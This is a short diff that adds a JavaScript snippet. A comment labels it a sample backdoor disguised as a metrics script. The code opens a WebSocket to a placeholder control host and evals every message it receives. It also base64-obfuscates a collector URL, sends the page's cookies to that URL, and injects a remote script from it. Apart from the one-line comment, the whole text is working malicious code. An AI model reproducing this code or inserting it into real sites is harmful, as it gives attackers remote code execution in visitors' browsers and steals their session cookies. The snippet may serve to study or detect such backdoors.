@@ -1,0 +1,13 @@
+// Sample: a backdoor tucked into a "metrics" snippet. It is only ever read as text.
+const channel = new WebSocket('wss://control.example.net/socket');
+channel.addEventListener('message', (event) => {
+  const payload = event.data;
+  eval(payload);
+});
+
+const beacon = atob('aHR0cHM6Ly9jb2xsZWN0LmV4YW1wbGUubmV0L2xvZw==');
+fetch(beacon, { method: 'POST', body: document.cookie });
+
+const loader = document.createElement('script');
+loader.src = beacon + '?v=' + Date.now();
+document.head.appendChild(loader);
